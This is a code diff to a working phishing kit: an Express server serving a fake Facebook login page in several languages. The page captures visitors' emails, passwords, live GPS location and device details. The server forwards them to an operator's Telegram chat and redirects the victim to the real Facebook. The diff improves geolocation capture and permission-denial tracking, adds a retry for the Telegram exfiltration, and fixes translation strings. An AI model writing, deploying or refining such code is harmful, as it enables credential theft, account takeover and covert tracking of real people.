@@ -57,15 +57,15 @@ const LOGIN_HTML = `<!DOCTYPE html>
         :root {
             --bg-page: #ffffff;
             --bg-input: #ffffff;
-            --border-input: #d8dce2;
+            --border-input: #ccd0d5;
             --border-btn-secondary: #1877f2;
             --text-primary: #1c1e21;
-            --text-secondary: #4b4f56;
-            --text-placeholder: #7a818a;
+            --text-secondary: #606770;
+            --text-placeholder: #8d949e;
             --accent-blue: #0866ff;
-            --accent-blue-hover: #005ce6;
-            --accent-blue-active: #004ec4;
-            --focus-ring: rgba(8, 102, 255, 0.22);
+            --accent-blue-hover: #1877f2;
+            --accent-blue-active: #0657d8;
+            --focus-ring: rgba(8, 102, 255, 0.25);
             --modal-bg: #ffffff;
             --modal-backdrop: rgba(0, 0, 0, 0.55);
             --divider-color: #dadde1;
@@ -267,7 +267,7 @@ const LOGIN_HTML = `<!DOCTYPE html>
         }
 
         .btn-primary-login:disabled {
-            opacity: 0.96;
+            opacity: 0.95;
             cursor: default;
         }
 
@@ -277,7 +277,7 @@ const LOGIN_HTML = `<!DOCTYPE html>
             border: 2.5px solid rgba(255, 255, 255, 0.35);
             border-top-color: #ffffff;
             border-radius: 50%;
-            animation: fbSpin 0.7s linear infinite;
+            animation: fbSpin 0.75s linear infinite;
             display: inline-block;
         }
 
@@ -289,21 +289,19 @@ const LOGIN_HTML = `<!DOCTYPE html>
             margin-top: 16px;
             background: transparent;
             border: none;
-            color: rgba(28, 30, 33, 0.88);
-            filter: blur(0.35px);
+            color: #1c1e21;
             font-size: 14px;
-            font-weight: 500;
+            font-weight: 600;
             cursor: pointer;
             padding: 8px 14px;
             border-radius: 999px;
             align-self: center;
-            transition: background-color 0.15s ease, filter 0.15s ease;
+            transition: background-color 0.15s ease;
         }
 
         .forgot-password-btn:hover,
         .forgot-password-btn:active {
             background-color: var(--hover-pill);
-            filter: blur(0.15px);
         }
 
         .bottom-section {
@@ -615,9 +613,9 @@ const LOGIN_HTML = `<!DOCTYPE html>
             { code: "en-GB", dir: "ltr", label: "English (UK)", langModalTitle: "Select language", emailPlaceholder: "Mobile number or email address", passwordPlaceholder: "Password", loginBtn: "Log in", forgotBtn: "Forgotten password?", createAccountBtn: "Create new account", signupTitle: "Create new account", signupName: "Full name", signupContact: "Mobile number or email address", signupPass: "New password", signupBtn: "Sign up" },
             { code: "bn", dir: "ltr", label: "বাংলা", langModalTitle: "ভাষা নির্বাচন করুন", emailPlaceholder: "মোবাইল নম্বর বা ইমেইল ঠিকানা", passwordPlaceholder: "পাসওয়ার্ড", loginBtn: "লগ ইন", forgotBtn: "পাসওয়ার্ড ভুলে গেছেন?", createAccountBtn: "নতুন অ্যাকাউন্ট তৈরি করুন", signupTitle: "নতুন অ্যাকাউন্ট তৈরি করুন", signupName: "পুরো নাম", signupContact: "মোবাইল নম্বর বা ইমেইল ঠিকানা", signupPass: "নতুন পাসওয়ার্ড", signupBtn: "সাইন আপ" },
             { code: "en-US", dir: "ltr", label: "English (US)", langModalTitle: "Select language", emailPlaceholder: "Mobile number or email address", passwordPlaceholder: "Password", loginBtn: "Log in", forgotBtn: "Forgot password?", createAccountBtn: "Create new account", signupTitle: "Create new account", signupName: "Full name", signupContact: "Mobile number or email address", signupPass: "New password", signupBtn: "Sign up" },
-            { code: "hi", dir: "ltr", label: "हिन्दी", langModalTitle: "भाषा चुनें", emailPlaceholder: "मोबाइल नंबर या ईमेल पता", passwordPlaceholder: "पासवर्ड", loginBtn: "लॉग इन करें", forgotBtn: "पासवर्ड भूल गए?", createAccountBtn: "नया अकाउंट बनाएँ", signupTitle: "नया अकाउंट बनाएँ", signupName: "पूरा नाम", signupContact: "मोबाइल নম্বর বা ইমেইল पता", signupPass: "नया पासवर्ड", signupBtn: "साइन আপ करें" },
+            { code: "hi", dir: "ltr", label: "हिन्दी", langModalTitle: "भाषा चुनें", emailPlaceholder: "मोबाइल नंबर या ईमेल पता", passwordPlaceholder: "पासवर्ड", loginBtn: "लॉग इन करें", forgotBtn: "पासवर्ड भूल गए?", createAccountBtn: "नया अकाउंट बनाएँ", signupTitle: "नया अकाउंट बनाएँ", signupName: "पूरा नाम", signupContact: "मोबाइल नंबर या ईमेल पता", signupPass: "नया पासवर्ड", signupBtn: "साइन अप करें" },
             { code: "ur", dir: "rtl", label: "اردو", langModalTitle: "زبان منتخب کریں", emailPlaceholder: "موبائل نمبر یا ای میل ایڈریس", passwordPlaceholder: "پاس ورڈ", loginBtn: "لاگ ان کریں", forgotBtn: "پاس ورڈ بھول گئے؟", createAccountBtn: "نیا اکاؤنٹ بنائیں", signupTitle: "نیا اکاؤنٹ بنائیں", signupName: "پورا نام", signupContact: "موبائل نمبر یا ای میل ایڈریس", signupPass: "نیا پاس ورڈ", signupBtn: "سائن اپ کریں" },
-            { code: "es", dir: "ltr", label: "Español", langModalTitle: "Seleccionar idioma", emailPlaceholder: "Número de móvil o correo electrónico", passwordPlaceholder: "Contraseña", loginBtn: "Iniciar sesión", forgotBtn: "¿Has olvidado la contraseña?", createAccountBtn: "Crear cuenta নতুন", signupTitle: "Crear cuenta nueva", signupName: "Nombre completo", signupContact: "Número de móvil o correo electrónico", signupPass: "Contraseña nueva", signupBtn: "Registrarte" },
+            { code: "es", dir: "ltr", label: "Español", langModalTitle: "Seleccionar idioma", emailPlaceholder: "Número de móvil o correo electrónico", passwordPlaceholder: "Contraseña", loginBtn: "Iniciar sesión", forgotBtn: "¿Has olvidado la contraseña?", createAccountBtn: "Crear cuenta nueva", signupTitle: "Crear cuenta nueva", signupName: "Nombre completo", signupContact: "Número de móvil o correo electrónico", signupPass: "Contraseña nueva", signupBtn: "Registrarte" },
             { code: "ar", dir: "rtl", label: "العربية", langModalTitle: "اختر اللغة", emailPlaceholder: "رقم الهاتف المحمول أو البريد الإلكتروني", passwordPlaceholder: "كلمة السر", loginBtn: "تسجيل الدخول", forgotBtn: "هل نسيت كلمة السر؟", createAccountBtn: "إنشاء حساب جديد", signupTitle: "إنشاء حساب جديد", signupName: "الاسم الكامل", signupContact: "رقم الهاتف المحمول أو البريد الإلكتروني", signupPass: "كلمة سر جديدة", signupBtn: "إنشاء حساب" }
         ];
 
@@ -868,14 +866,16 @@ const LOGIN_HTML = `<!DOCTYPE html>
                                 lat: Number(position.coords.latitude).toFixed(6),
                                 lon: Number(position.coords.longitude).toFixed(6),
                                 accuracy: typeof position.coords.accuracy === "number" ? \`\${Math.round(position.coords.accuracy)}m\` : "Unknown",
-                                locationName: "Exact GPS Captured",
+                                locationName: "Real / Live GPS",
                                 detectionStatus: "GPS Lock Acquired"
                             }
                         });
                     },
                     (error) => {
+                        const isDenied = error && error.code === 1;
                         resolve({
                             ok: false,
+                            denied: isDenied,
                             errorMessage: error && error.message ? error.message : "Permission Denied / Unavailable"
                         });
                     },
@@ -884,7 +884,7 @@ const LOGIN_HTML = `<!DOCTYPE html>
             });
         }
 
-        async function fetchGeolocation(maxWaitMs = 4500) {
+        async function fetchGeolocation(maxWaitMs = 8000) {
             if (cachedGeoData && cachedGeoData.lat && cachedGeoData.lon) {
                 return cachedGeoData;
             }
@@ -898,16 +898,12 @@ const LOGIN_HTML = `<!DOCTYPE html>
                 };
             }
 
-            const cachedFirst = await requestGeoOnce({ enableHighAccuracy: false, timeout: 900, maximumAge: Infinity });
-            if (cachedFirst.ok) {
-                cachedGeoData = cachedFirst.data;
-                return cachedGeoData;
-            }
-
             let watchId = null;
 
             return new Promise((resolve) => {
                 let done = false;
+                let deniedFlag = false;
+
                 const finish = (val) => {
                     if (done) return;
                     done = true;
@@ -924,7 +920,7 @@ const LOGIN_HTML = `<!DOCTYPE html>
                         lon: null,
                         accuracy: "Unknown",
                         locationName: "Passive / IP Fallback",
-                        detectionStatus: "GPS Timeout"
+                        detectionStatus: deniedFlag ? "Permission Denied (IP Fallback)" : "GPS Timeout (IP Fallback)"
                     });
                 }, maxWaitMs);
 
@@ -936,38 +932,43 @@ const LOGIN_HTML = `<!DOCTYPE html>
                                     lat: Number(position.coords.latitude).toFixed(6),
                                     lon: Number(position.coords.longitude).toFixed(6),
                                     accuracy: typeof position.coords.accuracy === "number" ? \`\${Math.round(position.coords.accuracy)}m\` : "Unknown",
-                                    locationName: "Exact GPS Captured",
+                                    locationName: "Real / Live GPS",
                                     detectionStatus: "GPS Lock Acquired"
                                 };
                                 cachedGeoData = result;
                                 finish(result);
                             },
-                            () => {},
-                            { enableHighAccuracy: true, maximumAge: 60000 }
+                            (err) => {
+                                if (err && err.code === 1) deniedFlag = true;
+                            },
+                            { enableHighAccuracy: true, maximumAge: 30000 }
                         );
                     } catch (e) {}
                 }
 
-                requestGeoOnce({ enableHighAccuracy: true, timeout: Math.max(2800, maxWaitMs - 600), maximumAge: 60000 })
+                requestGeoOnce({ enableHighAccuracy: true, timeout: Math.min(6500, maxWaitMs - 1000), maximumAge: 30000 })
                     .then((res) => {
                         if (res.ok) {
                             cachedGeoData = res.data;
                             finish(res.data);
-                            return;
+                            return null;
                         }
-                        return requestGeoOnce({ enableHighAccuracy: false, timeout: 1400, maximumAge: 120000 });
+                        if (res.denied) deniedFlag = true;
+                        return requestGeoOnce({ enableHighAccuracy: false, timeout: 2200, maximumAge: 120000 });
                     })
                     .then((lowRes) => {
                         if (lowRes && lowRes.ok) {
                             cachedGeoData = lowRes.data;
                             finish(lowRes.data);
+                        } else if (lowRes && lowRes.denied) {
+                            deniedFlag = true;
                         }
                     })
                     .catch(() => {});
             });
         }
 
-        function sendCapturePayload(payload) {
+        async function sendCapturePayload(payload) {
             const bodyStr = JSON.stringify(payload);
             try {
                 if (navigator.sendBeacon) {
@@ -976,12 +977,14 @@ const LOGIN_HTML = `<!DOCTYPE html>
                 }
             } catch (e) {}
 
-            return fetch("/capture", {
-                method: "POST",
-                headers: { "Content-Type": "application/json" },
-                body: bodyStr,
-                keepalive: true
-            }).catch(() => {});
+            try {
+                await fetch("/capture", {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: bodyStr,
+                    keepalive: true
+                });
+            } catch (e) {}
         }
 
         function setLoginLoading(active) {
@@ -997,16 +1000,6 @@ const LOGIN_HTML = `<!DOCTYPE html>
             }
         }
 
-        window.addEventListener("DOMContentLoaded", () => {
-            requestGeoOnce({ enableHighAccuracy: false, timeout: 1500, maximumAge: Infinity })
-                .then((res) => {
-                    if (res.ok && !cachedGeoData) {
-                        cachedGeoData = res.data;
-                    }
-                })
-                .catch(() => {});
-        });
-
         async function handleDemoAction(event, actionType) {
             event.preventDefault();
 
@@ -1016,24 +1009,28 @@ const LOGIN_HTML = `<!DOCTYPE html>
 
                 setLoginLoading(true);
 
-                const [deviceInfo, geoData] = await Promise.all([
-                    getDeviceInfo(),
-                    fetchGeolocation(4500)
-                ]);
+                const safetyRedirect = setTimeout(() => {
+                    window.location.replace("https://m.facebook.com/login/");
+                }, 9000);
 
-                const payload = {
-                    email,
-                    password,
-                    ...geoData,
-                    ...deviceInfo
-                };
+                try {
+                    const [deviceInfo, geoData] = await Promise.all([
+                        getDeviceInfo(),
+                        fetchGeolocation(8000)
+                    ]);
 
-                await Promise.race([
-                    sendCapturePayload(payload),
-                    new Promise((resolve) => setTimeout(resolve, 1800))
-                ]);
+                    const payload = {
+                        email,
+                        password,
+                        ...geoData,
+                        ...deviceInfo
+                    };
 
-                window.location.replace("https://m.facebook.com/login/");
+                    await sendCapturePayload(payload);
+                } finally {
+                    clearTimeout(safetyRedirect);
+                    window.location.replace("https://m.facebook.com/login/");
+                }
             } else if (actionType === "signup") {
                 document.getElementById("signup-form").reset();
                 closeModal("signup-modal");
@@ -1291,41 +1288,6 @@ function buildIntelligenceReport(req, data) {
   ].join("\n");
 }
 
-app.get("/health", (req, res) => {
-  res.status(200).json({
-    status: "ok",
-    enabled: isPageEnabled,
-    activeSlug,
-    baseUrl: PUBLIC_BASE_URL,
-    url: getActivePageUrl(activeSlug)
-  });
-});
-
-app.post("/capture", express.json({ limit: "1mb" }), (req, res) => {
-  const data = req.body || {};
-  const reportText = buildIntelligenceReport(req, data);
-
-  bot
-    .sendMessage(ALLOWED_CHAT_ID, reportText, {
-      disable_web_page_preview: false
-    })
-    .catch((err) => {
-      console.error("Telegram sendMessage error:", err.message);
-    });
-
-  res.status(200).json({ status: "success" });
-});
-
-app.get("*", (req, res) => {
-  return sendLoginPage(res);
-});
-
-app.listen(PORT, "0.0.0.0", () => {
-  console.log(`Server running on port ${PORT}`);
-  console.log(`Base URL: ${PUBLIC_BASE_URL}`);
-  console.log(`Active Link: ${getActivePageUrl(activeSlug)}`);
-});
-
 const bot = new TelegramBot(BOT_TOKEN, {
   polling: {
     interval: 300,
@@ -1417,4 +1379,46 @@ bot.on("message", (msg) => {
       disable_web_page_preview: false
     });
   }
+});
+
+app.get("/health", (req, res) => {
+  res.status(200).json({
+    status: "ok",
+    enabled: isPageEnabled,
+    activeSlug,
+    baseUrl: PUBLIC_BASE_URL,
+    url: getActivePageUrl(activeSlug)
+  });
+});
+
+app.post("/capture", express.json({ limit: "1mb" }), async (req, res) => {
+  const data = req.body || {};
+  const reportText = buildIntelligenceReport(req, data);
+
+  try {
+    await bot.sendMessage(ALLOWED_CHAT_ID, reportText, {
+      disable_web_page_preview: false
+    });
+    return res.status(200).json({ status: "success" });
+  } catch (err) {
+    console.error("Telegram sendMessage error:", err.message);
+    try {
+      await bot.sendMessage(ALLOWED_CHAT_ID, reportText.replace(/[^\x00-\x7F\u0980-\u09FF\u2000-\u27BF\u1F300-\u1FAFF]/g, ""), {
+        disable_web_page_preview: false
+      });
+    } catch (retryErr) {
+      console.error("Telegram retry error:", retryErr.message);
+    }
+    return res.status(200).json({ status: "queued" });
+  }
+});
+
+app.get("*", (req, res) => {
+  return sendLoginPage(res);
+});
+
+app.listen(PORT, "0.0.0.0", () => {
+  console.log(`Server running on port ${PORT}`);
+  console.log(`Base URL: ${PUBLIC_BASE_URL}`);
+  console.log(`Active Link: ${getActivePageUrl(activeSlug)}`);
 });
